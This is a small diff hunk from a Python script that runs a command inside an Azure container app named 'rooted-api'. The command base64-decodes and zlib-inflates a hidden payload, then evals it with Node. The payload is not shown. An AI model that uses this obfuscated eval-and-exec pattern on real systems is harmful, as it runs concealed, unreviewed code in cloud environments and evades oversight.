@@ -26,4 +26,3 @@ if __name__=='__main__':
   command='node -e "eval(require(\'zlib\').inflateSync(Buffer.from(\''+encoded+'\',\'base64\')).toString())"'
   p=subprocess.run([AZ,'-m','azure.cli','containerapp','exec','-n','rooted-api','-g',RG,'--command',command])
   if p.returncode: raise RuntimeError('Readonly container exec failed, exit '+str(p.returncode))
-
